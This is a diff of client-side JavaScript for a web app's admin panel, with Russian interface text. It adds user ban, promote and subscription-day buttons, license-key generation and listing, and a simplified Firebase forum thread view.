+        var tdAct = document.createElement('td'); 
+        tdAct.style.padding = '10px'; 
+        tdAct.style.borderBottom = '1px solid rgba(255,255,255,0.05)';
+        
+        function mkBtn(label, action, amount, isDanger){
+          var b = document.createElement('button'); 
+          b.className = 'xp-btn ' + (isDanger ? 'danger' : ''); 
+          b.style.cssText = 'padding:4px 8px; font-size:10px; margin:2px;'; 
+          b.textContent = label;
           b.onclick = function(){ adminAction(u.username, action, amount); };
           return b;
         }
-        tdAct.appendChild(mkBtn(u.banned ? 'Unban' : 'Ban', u.banned ? 'unban' : 'ban', 0));
-        tdAct.appendChild(mkBtn('+30d', 'add_days', 30));
-        tdAct.appendChild(mkBtn('-30d', 'remove_days', 30));
-        tr.appendChild(tdAct); tbody.appendChild(tr);
+        
+        tdAct.appendChild(mkBtn(u.banned ? 'Unban' : 'Ban', u.banned ? 'unban' : 'ban', 0, u.banned ? false : true));
+        tdAct.appendChild(mkBtn('+30d', 'add_days', 30, false));
+        tdAct.appendChild(mkBtn('-30d', 'remove_days', 30, true));
+        tdAct.appendChild(mkBtn(u.role === 'admin' ? 'Demote' : 'Promote', u.role === 'admin' ? 'remove_admin' : 'make_admin', 0, false));
+        
+        tr.appendChild(tdAct); 
+        tbody.appendChild(tr);
       });
-    }).catch(function(){});
+    })
+    .catch(function(e){ 
+      tbody.innerHTML = '<tr><td colspan="5" style="text-align:center; color:var(--red); padding:20px;">Ошибка: ' + escapeHtml(e.message) + '</td></tr>';
+    });
 }
+
 window.adminAction = function(username, action, amount){
   if (!confirm('Вы уверены? ' + action + ' для ' + username)) return;
   fetch('/admin_action', {
@@ -1026,6 +900,31 @@ window.adminAction = function(username, action, amount){
     .catch(function(e){ alert(e.message || 'Сервер недоступен'); });
 };
 
+// --- КЛЮЧИ ---
+window.genKey = function(days){
+  fetch('/generate_key?days=' + days, { method:'POST' })
+    .then(function(r){ return r.json(); })
+    .then(function(data){ if (data.key) { alert('Ключ создан: ' + data.key); loadKeys(); } else alert(data.error || 'Error'); })
+    .catch(function(){ alert('Сервер недоступен'); });
+};
+function loadKeys(){
+  if (meRole !== 'admin') return;
+  var list = $('keysList'); if (!list) return;
+  list.innerHTML = 'Загрузка...';
+  fetch('/get_keys').then(function(r){ if (!r.ok) throw 0; return r.json(); })
+    .then(function(data){
+      list.innerHTML = '';
+      (data.keys || []).forEach(function(k){
+        var d = document.createElement('div');
+        d.style.cssText = 'background:rgba(0,0,0,0.5); padding:8px; border:1px solid var(--border); border-radius:6px; font-family:var(--font-mono); color:var(--accent); margin-bottom:6px; display:flex; justify-content:space-between;';
+        d.innerHTML = '<span>' + k.key + '</span><span style="color:var(--text-muted);">' + (k.days||0) + ' дн.</span>';
+        list.appendChild(d);
+      });
+    }).catch(function(){ list.innerHTML = 'Ошибка загрузки'; });
+}
+
+// --- FORUM ---
+let firebaseDb = null, firebaseLoading = false, infoThreadsCache = [];
 function loadForum(){
   if (!firebaseDb) { initFirebaseAndForum(); return; }
   subscribeForum();
@@ -1084,15 +983,7 @@ function subscribeForum(){
 window.viewThread = function(id){
   var t = infoThreadsCache.find(function(x){ return x.id === id; });
   if (!t) return;
-  var l = $('info-thread-list-wrap'); if (l) l.style.display = 'none';
-  var v = $('info-thread-view'); if (v) v.style.display = 'flex';
-  setText('tvTitle', t.title || '');
-  setText('tvMeta', 'Автор: ' + (t.author || ''));
-  setText('tvContent', t.content || '');
-};
-window.closeThreadView = function(){
-  var v = $('info-thread-view'); if (v) v.style.display = 'none';
-  var l = $('info-thread-list-wrap'); if (l) l.style.display = 'flex';
+  alert('Тема: ' + t.title + '\n\n' + t.content); // Упрощенно для примера
 };
 window.createNewThread = function(){
   if (!firebaseDb) { alert('Firebase не загружен'); return; }
@@ -1111,28 +1002,25 @@ window.createNewThread = function(){
 window.openNewThreadModal = function(){ var m = $('newThreadModal'); if (m) m.style.display = 'flex'; };
 window.closeNewThreadModal = function(){ var m = $('newThreadModal'); if (m) m.style.display = 'none'; };
 
+// --- INIT ---
 (function init(){
   connectWs();
-  updateCounts();
   var savedAccent = localStorage.getItem('kara_accent');
   if (savedAccent) {
     var el = $('settingAccent'); if (el) el.value = savedAccent;
     document.documentElement.style.setProperty('--accent', savedAccent);
   }
   fetch('/me').then(r=>r.json()).then(me => {
+    meUsername = me.username || 'local';
     meRole = me.role || 'user';
-    setText('pUsername', me.username || 'local');
+    setText('pUsername', meUsername);
     setText('pRole', meRole);
     setText('pSub', me.expires_at ? new Date(me.expires_at).toLocaleDateString() : 'Lifetime');
-    setText('headerUsername', me.username || 'local');
+    setText('headerUsername', meUsername);
     
-    // ПРОВЕРКА РОЛИ
     if (meRole === 'admin') {
-      var akp = $('adminKeyPanel'); if (akp) akp.style.display = 'block';
+      var navKeys = $('navKeys'); if (navKeys) navKeys.style.display = 'flex';
       var navAdm = $('navAdmin'); if (navAdm) navAdm.style.display = 'flex';
-    } else {
-      var akp = $('adminKeyPanel'); if (akp) akp.style.display = 'none';
-      var navAdm = $('navAdmin'); if (navAdm) navAdm.style.display = 'none';
     }
   }).catch(()=>{});
 })();
